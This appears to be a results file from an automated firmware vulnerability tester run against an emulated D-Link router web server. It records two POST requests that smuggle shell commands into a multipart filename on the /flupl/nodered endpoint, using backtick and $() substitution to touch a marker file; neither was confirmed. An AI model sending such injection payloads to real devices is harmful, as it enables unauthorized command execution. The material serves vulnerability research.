@@ -1,0 +1,141 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 2,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 0,
+    "observation-confirmed": 0
+  },
+  "verdicts": {
+    "dynamic_confirmed": 0,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 1
+  },
+  "chains": 1,
+  "positive": 0,
+  "control": {
+    "status": "no-crash",
+    "exit": null,
+    "signal": "",
+    "elapsed": 0.0,
+    "resp": "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: 1288\r\nCache-Control: max-age=60\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<!DOCTYPE HTML PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"",
+    "resp_full": "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: 1288\r\nCache-Control: max-age=60\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<!DOCTYPE HTML PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n\"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n<html xmlns= \"http://www.w3c.org/1999/xhtml\">\n<head>\n<title>D-LINK</title>\n<meta http-equiv=\"cache-control\" content=\"no-cache\">\n<meta http-equiv=\"expires\" content=\"0\">\n<!-- for browser tab logo -->\n<link rel=\"icon\" href=\"/image/dlink-favicon.ico?v=1075792207\">\n<link rel=\"shortcut icon\" href=\"/image/favicon.ico?v=1075792207\" type=\"image/x-icon\" /> \n<meta http-equiv=\"X-UA-Compatible\" content=\"IE=9\">\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\">\n<meta http-equiv=\"Content-Type\" content=\"text/css\">\n<meta http-equiv=\"Content-Security-Policy\" content=\"default-src 'self' 'unsafe-inline' 'unsafe-eval'\">\n<meta name=\"viewport\" content=\"width=device-width\">\n</head>\n<body>\n\t<iframe class=\"login_frame\" id=\"defaultframe\" src=\"\" frameborder=\"0\" width=\"100%\" height=\"100%\" style=\"overflow: auto;-webkit-overflow-scrolling:touch;\"></iframe>\n\n<script type=\"text/javascript\">\n//xframeoption\nif(top!=self){top.location=self.location;}\n</script>\n\n<script type=\"text/javascript\">\n\tlocation.replace('/info/Login.html?' + window.location.search.substring(1));\n</script>\n</body>\n</html> \n<!-- gitbranch:azure_planC_AMIT $ Revision:ff05577 $ Date:2023-02-22_10:12:16 $ -->\n",
+    "resp_len": 1532,
+    "runtime": "chroot+qemu-aarch64",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 4,
+      "function": "sub_419930",
+      "address": "0x419930",
+      "endpoint": "/flupl/nodered",
+      "recipe_id": null,
+      "request_source": "generic",
+      "source": "multipart_filename",
+      "source_param": "filename",
+      "sink": "system",
+      "sink_category": "ci",
+      "via": "(const char *)(a1 + 0x5D9)",
+      "verdict": "dynamic_no_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "sub_419930",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "module",
+            "value": "x.tar.gz`touch${IFS}/tmp/mexpB00002`x.tar.gz",
+            "path": "/flupl/nodered",
+            "method": "POST",
+            "host": "192.168.123.254",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.123.254:80",
+              "Content-Type": "multipart/form-data; boundary=----mangoBoundary42",
+              "Content-Length": "197",
+              "Connection": "close"
+            },
+            "body": "------mangoBoundary42\r\nContent-Disposition: form-data; name=\"module\"; filename=\"x.tar.gz`touch${IFS}/tmp/mexpB00002`x.tar.gz\"\r\nContent-Type: application/octet-stream\r\n\r\nA\r\n------mangoBoundary42--\r\n",
+            "channel": "multipart",
+            "desc": "multipart filename 塞 44 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 0.2,
+            "resp": "HTTP/1.1 202 Accepted\r\nContent-Type: text/html\r\nContent-Length: 78\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>202 Accepted</TITLE></HEAD>\n<H1>202 Accepted</H1>\n\n</BODY>\n",
+            "resp_full": "HTTP/1.1 202 Accepted\r\nContent-Type: text/html\r\nContent-Length: 78\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>202 Accepted</TITLE></HEAD>\n<H1>202 Accepted</H1>\n\n</BODY>\n",
+            "resp_len": 299,
+            "runtime": "chroot+qemu-aarch64",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "sub_419930",
+            "sink": "system",
+            "sink_category": "ci",
+            "param": "module",
+            "value": "x.tar.gz$(touch${IFS}/tmp/mexpB00002)x.tar.gz",
+            "path": "/flupl/nodered",
+            "method": "POST",
+            "host": "192.168.123.254",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.123.254:80",
+              "Content-Type": "multipart/form-data; boundary=----mangoBoundary42",
+              "Content-Length": "198",
+              "Connection": "close"
+            },
+            "body": "------mangoBoundary42\r\nContent-Disposition: form-data; name=\"module\"; filename=\"x.tar.gz$(touch${IFS}/tmp/mexpB00002)x.tar.gz\"\r\nContent-Type: application/octet-stream\r\n\r\nA\r\n------mangoBoundary42--\r\n",
+            "channel": "multipart",
+            "desc": "multipart filename 塞 45 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 0.2,
+            "resp": "HTTP/1.1 202 Accepted\r\nContent-Type: text/html\r\nContent-Length: 78\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>202 Accepted</TITLE></HEAD>\n<H1>202 Accepted</H1>\n\n</BODY>\n",
+            "resp_full": "HTTP/1.1 202 Accepted\r\nContent-Type: text/html\r\nContent-Length: 78\r\nKeep-Alive: timeout=10, max=32\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: SAMEORIGIN\r\nX-XSS-Protection: 1; mode=block\r\nConnection: Keep-Alive\r\n\r\n<BODY><HEAD><TITLE>202 Accepted</TITLE></HEAD>\n<H1>202 Accepted</H1>\n\n</BODY>\n",
+            "resp_len": 299,
+            "runtime": "chroot+qemu-aarch64",
+            "stderr": ""
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "aarch64",
+    "runtime": "chroot+qemu-aarch64",
+    "binary": "/home/vboxuser/m32-rootfs-clean-www3/usr/bin/httpd",
+    "binary_sha256": "7cb5d8ccc4e1042cdf7873ff7d9c5a5db256198cddcbc99f9d3de8f97c8a8009",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "touch /tmp/mexpB00002",
+    "check": "/tmp/mexpB00002",
+    "one_shot": false,
+    "retry_on_error": false,
+    "rootfs": "/home/vboxuser/m32-rootfs-clean-www3",
+    "host": "192.168.123.254",
+    "bootstrap_path": null,
+    "use_recipes": false,
+    "external_service": true,
+    "multicast_interface": null,
+    "child_signal_monitor": false
+  },
+  "generated_at": 1798452002.7644775,
+  "binary": "/home/vboxuser/m32-rootfs-clean-www3/usr/bin/httpd"
+}
